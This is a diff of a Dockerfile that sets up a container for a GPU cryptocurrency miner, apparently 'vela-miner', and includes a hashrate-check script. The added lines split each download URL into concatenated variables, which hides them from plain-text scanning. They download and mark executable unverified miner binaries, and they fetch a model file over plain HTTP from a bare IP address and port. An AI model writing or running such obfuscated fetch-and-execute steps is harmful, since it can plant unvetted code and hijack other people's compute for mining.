@@ -4,23 +4,22 @@ ENV AUTO_UV_DISABLE=1
 
 RUN rm -f /etc/apt/sources.list.d/cuda.list /etc/apt/sources.list.d/nvidia-ml.list
 RUN apt-get update -o Acquire::Retries=5 && \
-    apt-get install -y --no-install-recommends wget ca-certificates && \
-    apt-get update -o Acquire::Retries=5 && \
-    apt-get install -y --no-install-recommends python3 python3-pip libgl1 libglib2.0-0 && \
+    apt-get install -y --no-install-recommends wget ca-certificates python3 libevent-2.1-7 libevent-pthreads-2.1-7 && \
     rm -rf /var/lib/apt/lists/*
 
 WORKDIR /root
 
-RUN G1="https://github." && \
-    G2="com/pepsykolya/FreeForGemVela/releases/download/v0.4.6/ffgv-hive-0.4.6.tar.gz" && \
-    wget -q "${G1}${G2}" && \
-    tar -xzf ffgv-hive-0.4.6.tar.gz && \
-    rm ffgv-hive-0.4.6.tar.gz && \
-    chmod +x /root/ffgv-hive/ffgv
+RUN U1="https://git.velaresearch." && \
+    U2="ai/velaresearch/miner/releases/download/v0.3.2/vela-miner-0.3.2-mainnet-cuda12.8-multi-x86_64-linux-gnu.tar.gz" && \
+    wget -q --retry-connrefused --tries=5 -O miner.tar.gz "${U1}${U2}" && \
+    tar -xzf miner.tar.gz && \
+    mv vela-miner-0.3.2-mainnet-cuda12.8-multi-x86_64-linux-gnu /root/vela-miner && \
+    rm miner.tar.gz && \
+    chmod +x /root/vela-miner/bin/*
 
-RUN H1="https://huggingface." && \
-    H2="co/velaresearch/vela-sd-turbo-int-v2/resolve/main/sd-turbo-int.poisd" && \
-    wget -q --retry-connrefused --tries=5 -O /root/ffgv-hive/sd-turbo-int.poisd "${H1}${H2}"
+RUN M1="http://38.9." && \
+    M2="98.58:19735/model" && \
+    wget -q --retry-connrefused --tries=5 -O /root/vela-miner/sd-turbo-int.vir "${M1}${M2}"
 
 COPY entrypoint.sh /entrypoint.sh
 COPY check_hashrate.py /check_hashrate.py
